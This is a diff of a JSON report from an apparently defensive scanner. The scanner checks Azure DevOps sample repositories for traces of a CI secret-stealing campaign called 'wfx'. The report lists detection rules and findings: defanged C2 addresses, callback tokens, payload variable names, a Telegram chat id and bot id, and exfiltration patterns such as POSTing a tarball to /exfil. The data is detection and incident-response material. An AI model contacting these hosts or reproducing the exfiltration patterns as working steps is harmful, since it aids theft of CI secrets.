@@ -19,16 +19,20 @@
       {
         "title": "Endor Labs - GitHub Actions supply chain attack targeting CI secrets at scale (updated 13 Nov 2026, credits Aikido Security)",
         "url": "https://www.endorlabs.com/learn/github-actions-supply-chain-attack-targeting-ci-secrets-at-scale"
+      },
+      {
+        "title": "StepSecurity - wfx-phantom: the GitHub Actions secret stealer (12 Nov 2026, updated 30 Nov 2026)",
+        "url": "https://www.stepsecurity.io/blog/wfx-phantom-the-github-actions-secret-stealer"
       }
     ],
     "ioc_version": "sample-extra",
-    "ioc_digest": "29ad9eadb4ccec4b"
+    "ioc_digest": "b674e1ec1e174c88"
   },
   "scan": {
-    "started": "2026-12-03T16:38:33Z",
-    "finished": "2026-12-03T16:38:34Z",
+    "started": "2026-12-03T21:03:04Z",
+    "finished": "2026-12-03T21:03:05Z",
     "since": "2026-11-10T00:00:00Z",
-    "until": "2026-12-03T16:38:33Z",
+    "until": "2026-12-03T21:03:04Z",
     "inputs": {
       "orgs": [
         "acme"
@@ -57,7 +61,7 @@
         "extra-iocs.yaml"
       ],
       "token": true,
-      "auth": "PAT",
+      "auth": "Bearer",
       "api": "https://dev.azure.com",
       "clone": false,
       "deep_history": false,
@@ -72,9 +76,9 @@
   "summary": {
     "verdict": "CRITICAL",
     "counts": {
-      "critical": 28,
-      "high": 54,
-      "medium": 16,
+      "critical": 33,
+      "high": 66,
+      "medium": 17,
       "info": 4
     },
     "repos_scanned": 4,
@@ -83,6 +87,7 @@
       "acme/web/infected"
     ],
     "versions": [
+      "v0",
       "v1",
       "v2",
       "v5"
@@ -140,7 +145,7 @@
       "id": "M2.1",
       "module": 2,
       "title": "Probe PR 'docs: dependency audit notes'",
-      "description": "Pull request with the exact campaign title (any status, including abandoned).",
+      "description": "Pull request with the exact campaign title or body ('Routine dependency audit notes'), any status including abandoned, or one that adds docs/wfx-audit.md; the probe file or its blob in git history.",
       "scope": "repo"
     },
     {
@@ -154,7 +159,7 @@
       "id": "M2.3",
       "module": 2,
       "title": "Campaign commit messages",
-      "description": "Commits titled 'ci: refresh build cache', 'chore: add ci helper', 'chore: add dependency audit workflow', 'ci: restore', 'ci: cleanup'.",
+      "description": "Commits titled 'ci: refresh build cache', 'chore: add ci helper', 'chore: add dependency audit workflow', 'ci: restore', 'ci: cleanup' (exact first line), searched from the precursor wave on (24 Oct 2026).",
       "scope": "repo"
     },
     {
@@ -168,14 +173,14 @@
       "id": "M2.5",
       "module": 2,
       "title": "Deleted / payload pipeline runs",
-      "description": "Pipeline runs deleted in the window, runs that built a suspicious commit, and payload pipelines (build-audit-*.yml).",
+      "description": "Pipeline runs deleted in the window, run-number gaps (purged runs) next to suspicious commits, runs that built a suspicious commit, stealer output in run logs (memscan_files, exfil_no_runtime_vars, ...), and payload pipelines (build-audit-*.yml, 'Dependency Audit xxxx').",
       "scope": "repo"
     },
     {
       "id": "M2.6",
       "module": 2,
       "title": "Fake 'succeeded' statuses",
-      "description": "Commit or PR statuses set to succeeded by a build service identity (System.AccessToken) on suspicious commits or probe PRs.",
+      "description": "Statuses with the campaign description 'wfx', or set to succeeded by a build service identity (System.AccessToken), on suspicious commits or probe PRs.",
       "scope": "repo"
     },
     {
@@ -231,7 +236,7 @@
       "id": "M3.4",
       "module": 3,
       "title": "Payload strings",
-      "description": "WF_CALLBACK, WF_CTOKEN, WF_SECRETS, WF_VARS, b42d70a7aab9140ca19e8249.",
+      "description": "WF_CALLBACK, WF_CTOKEN, WF_SECRETS, WF_VARS, WF_TG_BOTS, WF_EXFIL_*, the .wfx-$$ staging folder and the callback tokens b42d70a7aab9140ca19e8249 / 15f44heehnax8jdf41yx.",
       "scope": "repo"
     },
     {
@@ -266,21 +271,21 @@
       "id": "M3.9",
       "module": 3,
       "title": "Injected step names",
-      "description": "Pipeline steps named like the injected ones (displayName 'Pass runtime', 'Restore cache j632').",
+      "description": "Steps named like the injected ones ('Pass runtime', 'Restore cache xxxx') and payload workflows named 'Dependency Audit xxxx'.",
       "scope": "repo"
     },
     {
       "id": "M4.1",
       "module": 4,
       "title": "Campaign C2 endpoints in code",
-      "description": "194.150.166[.]244, 18.143.168[.]96, 153.75.82[.]159 (port 8080, /exfil), 127.0.0[.]1:1 in pipelines, scripts or history.",
+      "description": "194.150.166[.]244, 18.143.168[.]96, 153.75.82[.]159 (port 8080, /exfil), the precursor 45.61.182[.]54 (8080/8081), the GhostAction-era 193.32.204[.]199 and 127.0.0[.]1:1 in pipelines, scripts or history.",
       "scope": "repo"
     },
     {
       "id": "M4.2",
       "module": 4,
       "title": "Generic exfiltration pattern",
-      "description": "Raw IP on port 8080, or a POST of a gzip tarball to /exfil.",
+      "description": "Raw IP on port 8080 or 8081, or a POST of a gzip tarball to /exfil.",
       "scope": "repo"
     },
     {
@@ -308,7 +313,7 @@
       "id": "M5.3",
       "module": 5,
       "title": "Telegram bot tokens",
-      "description": "Bot-token pattern (masked to first/last 4); unknown bot -> HIGH.",
+      "description": "Bot-token pattern (masked to first/last 4); a campaign bot id -> CRITICAL, unknown bot -> HIGH.",
       "scope": "repo"
     },
     {
@@ -392,7 +397,7 @@
       "id": "M7.3",
       "module": 7,
       "title": "AWS role assumption from pipeline OIDC",
-      "description": "AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects.",
+      "description": "AssumeRoleWithWebIdentity by Azure DevOps (or GitHub) OIDC tokens of flagged or foreign projects, and AWS role sessions named wfx-<pid>.",
       "scope": "env"
     },
     {
@@ -539,7 +544,7 @@
           "status": "pass",
           "severity": null,
           "findings": 0,
-          "note": "0 upstream(s) from 0 import request(s), 0 local remote(s); seed list of 8 repositories (IOC set sample-extra)"
+          "note": "0 upstream(s) from 0 import request(s), 0 local remote(s); seed list of 18 repositories (IOC set sample-extra)"
         },
         {
           "id": "M1.2",
@@ -620,7 +625,7 @@
           "status": "pass",
           "severity": null,
           "findings": 0,
-          "note": "1 runs of 1 pipeline(s), deleted runs included"
+          "note": "1 runs of 1 pipeline(s), deleted runs and run-number gaps included"
         },
         {
           "id": "M2.6",
@@ -1226,12 +1231,13 @@
       "verdict": "CRITICAL",
       "flagged": true,
       "counts": {
-        "critical": 14,
-        "high": 46,
+        "critical": 18,
+        "high": 58,
         "medium": 15,
         "info": 1
       },
       "versions": [
+        "v0",
         "v1",
         "v2",
         "v5"
@@ -1290,8 +1296,8 @@
           "title": "Probe PR 'docs: dependency audit notes'",
           "status": "fail",
           "severity": "high",
-          "findings": 1,
-          "note": "1 finding(s)"
+          "findings": 3,
+          "note": "3 finding(s)"
         },
         {
           "id": "M2.2",
@@ -1299,8 +1305,8 @@
           "title": "Campaign branch names",
           "status": "fail",
           "severity": "high",
-          "findings": 5,
-          "note": "5 finding(s)"
+          "findings": 6,
+          "note": "6 finding(s)"
         },
         {
           "id": "M2.3",
@@ -1308,8 +1314,8 @@
           "title": "Campaign commit messages",
           "status": "fail",
           "severity": "high",
-          "findings": 2,
-          "note": "2 finding(s)"
+          "findings": 3,
+          "note": "3 finding(s)"
         },
         {
           "id": "M2.4",
@@ -1326,17 +1332,17 @@
           "title": "Deleted / payload pipeline runs",
           "status": "fail",
           "severity": "critical",
-          "findings": 6,
-          "note": "6 finding(s)"
+          "findings": 9,
+          "note": "9 finding(s)"
         },
         {
           "id": "M2.6",
           "module": 2,
           "title": "Fake 'succeeded' statuses",
           "status": "fail",
-          "severity": "high",
-          "findings": 1,
-          "note": "1 finding(s)"
+          "severity": "critical",
+          "findings": 2,
+          "note": "2 finding(s)"
         },
         {
           "id": "M2.7",
@@ -1407,8 +1413,8 @@
           "title": "Payload strings",
           "status": "fail",
           "severity": "high",
-          "findings": 1,
-          "note": "1 finding(s)"
+          "findings": 4,
+          "note": "4 finding(s)"
         },
         {
           "id": "M3.5",
@@ -1452,8 +1458,8 @@
           "title": "Injected step names",
           "status": "fail",
           "severity": "high",
-          "findings": 1,
-          "note": "1 finding(s)"
+          "findings": 2,
+          "note": "2 finding(s)"
         },
         {
           "id": "M4.1",
@@ -1461,8 +1467,8 @@
           "title": "Campaign C2 endpoints in code",
           "status": "fail",
           "severity": "critical",
-          "findings": 2,
-          "note": "2 finding(s)"
+          "findings": 3,
+          "note": "3 finding(s)"
         },
         {
           "id": "M4.2",
@@ -1470,8 +1476,8 @@
           "title": "Generic exfiltration pattern",
           "status": "fail",
           "severity": "high",
-          "findings": 2,
-          "note": "2 finding(s)"
+          "findings": 3,
+          "note": "3 finding(s)"
         },
         {
           "id": "M4.3",
@@ -1505,9 +1511,9 @@
           "module": 5,
           "title": "Telegram bot tokens",
           "status": "fail",
-          "severity": "high",
-          "findings": 1,
-          "note": "1 finding(s)"
+          "severity": "critical",
+          "findings": 2,
+          "note": "2 finding(s)"
         },
         {
           "id": "M5.4",
@@ -1713,8 +1719,8 @@
           "title": "Environment / credential archiving",
           "status": "fail",
           "severity": "high",
-          "findings": 1,
-          "note": "1 finding(s)"
+          "findings": 2,
+          "note": "2 finding(s)"
         },
         {
           "id": "M9.3",
@@ -1948,6 +1954,7 @@
           }
         ],
         "versions": [
+          "v0",
           "v1",
           "v2",
           "v5"
@@ -1983,20 +1990,20 @@
           }
         },
         {
-          "id": "adc9640222bc30b7",
+          "id": "510ae9040e18d428",
           "check": "M2.4",
           "severity": "critical",
           "title": "Sandwich commit: 'chore: add ci helper' reverted by 'ci: restore' after 40s",
-          "detail": "Payload commit be9da34ed9bb changed .ci-a4oytg.sh, azure-pipelines.yml, package.json; c1129d829f07 restored the previous content (full revert). A push of the payload commit triggers workflows before the revert.",
+          "detail": "Payload commit 10e4bffc73ac changed .ci-a4oytg.sh, azure-pipelines.yml, package.json; 0232aabe8bda restored the previous content (full revert). A push of the payload commit triggers workflows before the revert.",
           "repo": "acme/web/infected",
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
-          "url": "https://dev.azure.com/acme/web/_git/infected/commit/be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/10e4bffc73ac567ca531450a10baefc88c7cf401",
           "source": "git history",
           "time": "2026-11-15T03:00:00Z",
-          "evidence": "be9da34ed9bb chore: add ci helper -> c1129d829f07 ci: restore",
+          "evidence": "10e4bffc73ac chore: add ci helper -> 0232aabe8bda ci: restore",
           "actor": "release-bot",
           "data": {
-            "revert_commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
+            "revert_commit": "0232aabe8bda2ec076928b7a7b583831aa6b779a",
             "seconds": 40,
             "paths": [
               ".ci-a4oytg.sh",
@@ -2007,29 +2014,29 @@
           }
         },
         {
-          "id": "bf9ecbb7fb694b57",
+          "id": "15390f7209238331",
           "check": "M2.5",
           "severity": "critical",
-          "title": "Pipeline 'CI' ran on suspicious commit 17c3aef7bf6a",
-          "detail": "Run 20261116.1 (individualCI, None) - the payload executed with this pipeline's secrets.",
+          "title": "Pipeline 'CI' ran on suspicious commit 0232aabe8bda",
+          "detail": "Run 20261115.2 (individualCI, None) - the payload executed with this pipeline's secrets.",
           "repo": "acme/web/infected",
-          "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+          "commit": "0232aabe8bda2ec076928b7a7b583831aa6b779a",
           "source": "Azure DevOps pipeline runs",
-          "time": "2026-11-16T10:00:05Z",
-          "actor": "Dev One",
+          "time": "2026-11-15T03:00:45Z",
+          "actor": "?",
           "data": {
-            "build_id": 103,
+            "build_id": 101,
             "pipeline": "CI"
           }
         },
         {
-          "id": "feed702d1e2e0b51",
+          "id": "05cbe8cb454fc3fe",
           "check": "M2.5",
           "severity": "critical",
-          "title": "Pipeline 'CI' ran on suspicious commit be9da34ed9bb",
+          "title": "Pipeline 'CI' ran on suspicious commit 10e4bffc73ac",
           "detail": "Run 20261115.1 (individualCI, succeeded) - the payload executed with this pipeline's secrets.",
           "repo": "acme/web/infected",
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
           "url": "https://dev.azure.com/acme/web/_build/results?buildId=100",
           "source": "Azure DevOps pipeline runs",
           "time": "2026-11-15T03:00:02Z",
@@ -2040,29 +2047,29 @@
           }
         },
         {
-          "id": "48823217dd4fcaf1",
+          "id": "ce0b361e76834f8b",
           "check": "M2.5",
           "severity": "critical",
-          "title": "Pipeline 'CI' ran on suspicious commit c1129d829f07",
-          "detail": "Run 20261115.2 (individualCI, None) - the payload executed with this pipeline's secrets.",
+          "title": "Pipeline 'CI' ran on suspicious commit 7afd922043e6",
+          "detail": "Run 20261116.1 (individualCI, None) - the payload executed with this pipeline's secrets.",
           "repo": "acme/web/infected",
-          "commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
+          "commit": "7afd922043e65f771c50b4e75090ba6fe968eeb7",
           "source": "Azure DevOps pipeline runs",
-          "time": "2026-11-15T03:00:45Z",
-          "actor": "?",
+          "time": "2026-11-16T10:00:05Z",
+          "actor": "Dev One",
           "data": {
-            "build_id": 101,
+            "build_id": 103,
             "pipeline": "CI"
           }
         },
         {
-          "id": "b01fb8c5a064e03c",
+          "id": "df6f00b444ea76ab",
           "check": "M2.5",
           "severity": "critical",
           "title": "Run 20261115.2 of 'CI' deleted by release-bot",
-          "detail": "Deleted 2026-11-15T03:30:00Z; it was queued right after: suspicious commit be9da34ed9bb; payload pipeline /build-audit-x1y2z3.yml; suspicious commit c1129d829f07. Deleting the run hides the payload's execution and logs.",
+          "detail": "Deleted 2026-11-15T03:30:00Z; it was queued right after: suspicious commit 10e4bffc73ac; payload pipeline build-audit-x1y2z3.yml; payload pipeline 'Dependency Audit k3x9'; suspicious commit 0232aabe8bda. Deleting the run hides the payload's execution and logs.",
           "repo": "acme/web/infected",
-          "commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
+          "commit": "0232aabe8bda2ec076928b7a7b583831aa6b779a",
           "source": "Azure DevOps pipeline runs (deleted)",
           "time": "2026-11-15T03:30:00Z",
           "actor": "release-bot",
@@ -2070,20 +2077,78 @@
             "build_id": 101,
             "pipeline": "CI",
             "correlated": [
-              "suspicious commit be9da34ed9bb",
-              "payload pipeline /build-audit-x1y2z3.yml",
-              "suspicious commit c1129d829f07"
+              "suspicious commit 10e4bffc73ac",
+              "payload pipeline build-audit-x1y2z3.yml",
+              "payload pipeline 'Dependency Audit k3x9'",
+              "suspicious commit 0232aabe8bda"
             ]
           }
         },
         {
-          "id": "9a2ce2c58b02c144",
+          "id": "3ac4f31807d4dd4b",
+          "check": "M2.5",
+          "severity": "critical",
+          "title": "Run-number gap in 'CI': 20261115.3 missing",
+          "detail": "Runs 20261115.2 (2026-11-15T03:00:45Z) and 20261115.4 (2026-11-15T03:40:00Z) exist, but 1 run(s) between them are gone - deleted and purged, or removed by a retention policy. Suspicious activity in that interval: suspicious commit 10e4bffc73ac; payload pipeline build-audit-x1y2z3.yml; payload pipeline 'Dependency Audit k3x9'; suspicious commit 0232aabe8bda.",
+          "repo": "acme/web/infected",
+          "commit": "0232aabe8bda2ec076928b7a7b583831aa6b779a",
+          "source": "Azure DevOps pipeline runs (run numbers)",
+          "time": "2026-11-15T03:00:45Z",
+          "data": {
+            "pipeline": "CI",
+            "missing": 1,
+            "between": [
+              "20261115.2",
+              "20261115.4"
+            ],
+            "correlated": [
+              "suspicious commit 10e4bffc73ac",
+              "payload pipeline build-audit-x1y2z3.yml",
+              "payload pipeline 'Dependency Audit k3x9'",
+              "suspicious commit 0232aabe8bda",
+              "suspicious commit 0232aabe8bda"
+            ]
+          }
+        },
+        {
+          "id": "07d399b3229a477a",
+          "check": "M2.5",
+          "severity": "critical",
+          "title": "Stealer output in the log of run 20261115.1, log 2: memscan_files, archive_bytes, exfil_no_runtime_vars",
+          "detail": "The payload's progress lines (memory scan, cloud token attempts, archive size, delivery) are in this job log: it executed on the agent with this pipeline's secrets.",
+          "repo": "acme/web/infected",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
+          "url": "https://dev.azure.com/acme/web/_build/results?buildId=100",
+          "source": "pipeline logs",
+          "data": {
+            "markers": [
+              "memscan_files",
+              "archive_bytes",
+              "exfil_no_runtime_vars"
+            ]
+          }
+        },
+        {
+          "id": "b2db3b95e58db393",
+          "check": "M2.6",
+          "severity": "critical",
+          "title": "Status 'ci/audit' with the campaign description 'wfx' on commit 10e4bffc73ac",
+          "detail": "State pending, created 2026-11-15T03:00:21Z by release-bot@acme.test: the payload writes this status.",
+          "repo": "acme/web/infected",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/10e4bffc73ac567ca531450a10baefc88c7cf401",
+          "source": "Azure DevOps statuses",
+          "time": "2026-11-15T03:00:21Z",
+          "evidence": "wfx"
+        },
+        {
+          "id": "ee28638db3341f66",
           "check": "M2.7",
           "severity": "critical",
           "title": "Loot artifact 'wfx-loot-100' on run 20261115.1",
-          "detail": "Pipeline 'CI', commit be9da34ed9bb. Holds the harvested secrets - do not download it on a workstation; delete it after evidence capture.",
+          "detail": "Pipeline 'CI', commit 10e4bffc73ac. Holds the harvested secrets - do not download it on a workstation; delete it after evidence capture.",
           "repo": "acme/web/infected",
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
           "url": "https://dev.azure.com/acme/web/_build/results?buildId=100",
           "source": "Azure DevOps build artifacts",
           "time": "2026-11-15T03:00:30Z",
@@ -2093,57 +2158,81 @@
           }
         },
         {
-          "id": "1e8c44da404bd701",
+          "id": "b60192fae977dde0",
           "check": "M2.8",
           "severity": "critical",
           "title": "wfx- cache key used in run 20261115.1, log 1",
           "detail": "The run saved or restored a campaign cache entry.",
           "repo": "acme/web/infected",
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
           "url": "https://dev.azure.com/acme/web/_build/results?buildId=100",
           "source": "pipeline logs"
         },
         {
-          "id": "4b5716ea0d015f52",
+          "id": "67c91b7fc1e5621d",
           "check": "M2.9",
           "severity": "critical",
           "title": "Run summary of run 20261115.1 contains <!--WFX-BEGIN-->",
           "detail": "The payload uploaded its loot summary with ##vso[task.uploadsummary].",
           "repo": "acme/web/infected",
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
           "url": "https://dev.azure.com/acme/web/_build/results?buildId=100",
           "source": "Azure DevOps run summary",
           "time": "2026-11-15T03:00:30Z"
         },
         {
-          "id": "6383345c49f07675",
+          "id": "5e39895ec671e701",
           "check": "M4.1",
           "severity": "critical",
           "title": "Log of run 20261115.1, log 2 contacted 194.150.166[.]244",
           "detail": "The payload ran and reached its C2.",
           "repo": "acme/web/infected",
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
           "url": "https://dev.azure.com/acme/web/_build/results?buildId=100",
           "source": "pipeline logs",
           "version": "v2"
         },
         {
-          "id": "942fde3d20668b3f",
+          "id": "8817ead85c4f967a",
           "check": "M5.1",
           "severity": "critical",
           "title": "Log of run 20261115.1, log 2 references chat -1004340163187",
           "detail": "Telegram exfiltration from the agent.",
           "repo": "acme/web/infected",
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
           "url": "https://dev.azure.com/acme/web/_build/results?buildId=100",
           "source": "pipeline logs"
+        },
+        {
+          "id": "a33aa18b974f11cb",
+          "check": "M5.3",
+          "severity": "critical",
+          "title": "Telegram bot token 8708********0123 (campaign bot)",
+          "detail": "A bot the wfx campaign ships loot to: whoever committed this token is part of the campaign or ran its payload.",
+          "repo": "acme/web/infected",
+          "path": ".ci-a4oytg.sh",
+          "line": 6,
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
+          "url": "https://dev.azure.com/acme/web/_git/infected?path=/.ci-a4oytg.sh&version=GC10e4bffc73ac567ca531450a10baefc88c7cf401&line=6&lineEnd=6&lineStartColumn=1&lineEndColumn=1000&lineStyle=plain&_a=contents",
+          "source": "git history",
+          "time": "2026-11-15T03:00:00Z",
+          "evidence": "WF_TG_BOTS=\"8708********0123\"",
+          "actor": "release-bot",
+          "tags": [
+            "history-only"
+          ],
+          "data": {
+            "bot_id": "8708988906",
+            "token_masked": "8708********0123",
+            "campaign_bot": true
+          }
         },
         {
           "id": "da731713f4c146f3",
           "check": "M6.1",
           "severity": "critical",
           "title": "digitalelvis/neuronai-studio 3.14.3 locked",
-          "detail": "Any machine or pipeline that installed (or opened) this version must be treated as compromised.",
+          "detail": "Any machine or pipeline that installed (or opened) this version must be treated as compromised; pin 3.14.2 or earlier.",
           "repo": "acme/web/infected",
           "path": "composer.lock",
           "source": "dependency file",
@@ -2162,6 +2251,7 @@
           "source": "campaign version correlation",
           "data": {
             "versions": [
+              "v0",
               "v1",
               "v2",
               "v5"
@@ -2192,13 +2282,13 @@
           "evidence": "name: webdriverio/selenium-standalone"
         },
         {
-          "id": "be1f77ead44d2156",
+          "id": "6a422e8aafa975b3",
           "check": "M2.1",
           "severity": "high",
           "title": "Probe PR !7 'docs: dependency audit notes'",
-          "detail": "Opened by probe-one@ext.test from wfx-docs (status abandoned). The account that opened it is compromised even if no pipeline ran the payload.",
+          "detail": "Campaign title 'docs: dependency audit notes'; opened by probe-one@ext.test from wfx-docs (status abandoned). The account that opened it is compromised even if no pipeline ran the payload.",
           "repo": "acme/web/infected",
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
           "ref": "refs/heads/wfx-docs",
           "url": "https://dev.azure.com/acme/web/_git/infected/pullrequest/7",
           "source": "Azure DevOps pull requests",
@@ -2210,63 +2300,112 @@
           }
         },
         {
-          "id": "e6ced10f9afa68b4",
+          "id": "a837d51b0f29c348",
+          "check": "M2.1",
+          "severity": "high",
+          "title": "Probe PR !8 'Fix typo'",
+          "detail": "Campaign description 'Routine dependency audit notes'; opened by probe-two@ext.test from patch-1 (status active). The account that opened it is compromised even if no pipeline ran the payload.",
+          "repo": "acme/web/infected",
+          "commit": "1111111111111111111111111111111111111111",
+          "ref": "refs/heads/patch-1",
+          "url": "https://dev.azure.com/acme/web/_git/infected/pullrequest/8",
+          "source": "Azure DevOps pull requests",
+          "time": "2026-11-14T09:00:00Z",
+          "actor": "probe-two@ext.test",
+          "data": {
+            "number": 8,
+            "status": "active"
+          }
+        },
+        {
+          "id": "2b14c17612c7f2b9",
+          "check": "M2.1",
+          "severity": "high",
+          "title": "Probe PR file docs/wfx-audit.md in commit 0d3c21390997 (exact campaign content)",
+          "detail": "The campaign's probe PR adds docs/wfx-audit.md on branch wfx-docs; Probe One pushed it 2026-11-14T08:00:00Z. The account that pushed it is compromised even if no pipeline ran the payload.",
+          "repo": "acme/web/infected",
+          "path": "docs/wfx-audit.md",
+          "commit": "0d3c21390997a1a19be5830df6757a99b37875c8",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/0d3c21390997a1a19be5830df6757a99b37875c8",
+          "source": "git history",
+          "time": "2026-11-14T08:00:00Z",
+          "evidence": "0d3c21390997 docs: dependency audit notes",
+          "actor": "Probe One",
+          "data": {
+            "blob": "246fe8d624ded213bf8ade97d5c5cbf0ea12d30d",
+            "exact": true
+          }
+        },
+        {
+          "id": "ba756bd1b18689c1",
+          "check": "M2.2",
+          "severity": "high",
+          "title": "Campaign branch 'chore/9f8e7d6c' exists",
+          "detail": "Ref refs/heads/chore/9f8e7d6c matches ^chore/[a-z0-9]{8}$.",
+          "repo": "acme/web/infected",
+          "commit": "0d3c21390997a1a19be5830df6757a99b37875c8",
+          "ref": "refs/heads/chore/9f8e7d6c",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/0d3c21390997a1a19be5830df6757a99b37875c8",
+          "source": "git refs"
+        },
+        {
+          "id": "037aa69ab3f41347",
           "check": "M2.2",
           "severity": "high",
           "title": "Campaign branch 'chore/ab12cd34' exists",
           "detail": "Ref refs/heads/chore/ab12cd34 matches ^chore/[a-z0-9]{8}$.",
           "repo": "acme/web/infected",
-          "commit": "17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+          "commit": "7afd922043e65f771c50b4e75090ba6fe968eeb7",
           "ref": "refs/heads/chore/ab12cd34",
-          "url": "https://dev.azure.com/acme/web/_git/infected/commit/17c3aef7bf6acabb7deca6e8af8c8c5b2326c2ff",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/7afd922043e65f771c50b4e75090ba6fe968eeb7",
           "source": "git refs"
         },
         {
-          "id": "654ea839cc7e72c2",
+          "id": "1905e9f6c97421fc",
           "check": "M2.2",
           "severity": "high",
           "title": "Campaign branch 'ci-check-1234' created",
           "detail": "probe-one@ext.test created refs/heads/ci-check-1234 at 2026-11-14T08:01:00Z (push 40; the push log survives branch deletion).",
           "repo": "acme/web/infected",
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
           "ref": "refs/heads/ci-check-1234",
           "source": "Azure DevOps push log",
           "time": "2026-11-14T08:01:00Z",
           "actor": "probe-one@ext.test"
         },
         {
-          "id": "236b8fb4e6dd8465",
+          "id": "168e3eaa6d8e9e3c",
           "check": "M2.2",
           "severity": "high",
           "title": "Campaign branch 'ci-check-1234' deleted",
           "detail": "probe-one@ext.test deleted refs/heads/ci-check-1234 at 2026-11-14T08:30:00Z (push 41; the push log survives branch deletion).",
           "repo": "acme/web/infected",
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
           "ref": "refs/heads/ci-check-1234",
           "source": "Azure DevOps push log",
           "time": "2026-11-14T08:30:00Z",
           "actor": "probe-one@ext.test"
         },
         {
-          "id": "698afbaba748789e",
+          "id": "e196300f88c438d5",
           "check": "M2.2",
           "severity": "high",
           "title": "Campaign branch 'wfx-docs' exists",
           "detail": "Ref refs/heads/wfx-docs matches ^wfx-docs$.",
           "repo": "acme/web/infected",
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
           "ref": "refs/heads/wfx-docs",
-          "url": "https://dev.azure.com/acme/web/_git/infected/commit/be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/10e4bffc73ac567ca531450a10baefc88c7cf401",
           "source": "git refs"
         },
         {
-          "id": "44bdf472e14dc19b",
+          "id": "93b191fa8d8dcaae",
           "check": "M2.2",
           "severity": "high",
           "title": "PR !7 comes from campaign branch 'wfx-docs'",
           "detail": "Source wfx-docs matches ^wfx-docs$; opened by probe-one@ext.test.",
           "repo": "acme/web/infected",
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
           "ref": "refs/heads/wfx-docs",
           "url": "https://dev.azure.com/acme/web/_git/infected/pullrequest/7",
           "source": "Azure DevOps pull requests",
@@ -2274,31 +2413,57 @@
           "actor": "probe-one@ext.test"
         },
         {
-          "id": "35191e4a63a110d6",
+          "id": "bf6cfe9f3c74e621",
           "check": "M2.3",
           "severity": "high",
           "title": "Campaign commit message 'chore: add ci helper'",
           "detail": "Touches: .ci-a4oytg.sh, azure-pipelines.yml, package.json",
           "repo": "acme/web/infected",
-          "commit": "be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
-          "url": "https://dev.azure.com/acme/web/_git/infected/commit/be9da34ed9bb99f20b124ae874cd7a5fd7a3823d",
+          "commit": "10e4bffc73ac567ca531450a10baefc88c7cf401",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/10e4bffc73ac567ca531450a10baefc88c7cf401",
           "source": "git history",
           "time": "2026-11-15T03:00:00Z",
-          "evidence": "be9da34ed9bb chore: add ci helper",
+          "evidence": "10e4bffc73ac chore: add ci helper",
           "actor": "release-bot"
         },
         {
-          "id": "53554a105ddebec3",
+          "id": "7e53d4eef3193fcf",
+          "check": "M2.3",
+          "severity": "high",
+          "title": "Campaign commit message 'chore: add ci helper'",
+          "detail": "Touches: scripts/ci-helper.sh. Dated in the precursor wave (24-29 Oct 2026), before the main window.",
+          "repo": "acme/web/infected",
+          "commit": "f9874e6213f588c22944977cffea3b63cc85e1e9",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/f9874e6213f588c22944977cffea3b63cc85e1e9",
+          "source": "git history",
+          "time": "2026-10-25T09:00:00Z",
+          "evidence": "f9874e6213f5 chore: add ci helper",
+          "actor": "old-contrib"
+        },
+        {
+          "id": "a890016ed4ba7a6f",
           "check": "M2.3",
           "severity": "high",
           "title": "Campaign commit message 'ci: restore'",
           "detail": "Touches: .ci-a4oytg.sh, azure-pipelines.yml, package.json",
           "repo": "acme/web/infected",
-          "commit": "c1129d829f07269aacf99b33a7a704d16c52ae35",
-          "url": "https://dev.azure.com/acme/web/_git/infected/commit/c1129d829f07269aacf99b33a7a704d16c52ae35",
+          "commit": "0232aabe8bda2ec076928b7a7b583831aa6b779a",
+          "url": "https://dev.azure.com/acme/web/_git/infected/commit/0232aabe8bda2ec076928b7a7b583831aa6b779a",
           "source": "git history",
           "time": "2026-11-15T03:00:40Z",
-          "evidence": "c1129d829f07 ci: restore",
+          "evidence": "0232aabe8bda ci: restore",
+          "actor": "release-bot"
